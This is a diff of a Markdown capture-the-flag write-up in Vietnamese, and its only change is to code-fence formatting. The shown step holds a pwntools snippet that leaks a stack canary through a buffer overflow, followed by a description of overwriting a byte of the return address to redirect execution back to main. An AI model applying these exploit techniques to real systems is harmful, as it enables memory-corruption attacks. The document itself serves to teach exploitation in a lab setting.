@@ -32,13 +32,15 @@ ________________________________________________________________________________
 
 Bước 1 :
 - Leak canary :
-'''python
+
+
+```python
 payload = b'A'*25
 sa(b'> ',payload)
 p.recvuntil(b'A'*25)
 canary_leak = u64(b'\x00'+p.recv(7))
 info(b'CANARY LEAK :'+ hex(canary_leak).encode())
-'''
+```
 <img width="837" height="208" alt="image" src="https://github.com/user-attachments/assets/4b3d2f6d-4d5a-498d-b893-f5f6e3221934" />
 
 - Ghi đè 1 byte của địa chỉ rip đang trỏ đến là địa chỉ ngay sau hàm gift, Thay đổi địa chỉ trỏ đến sau hàm gift thành địa chỉ main
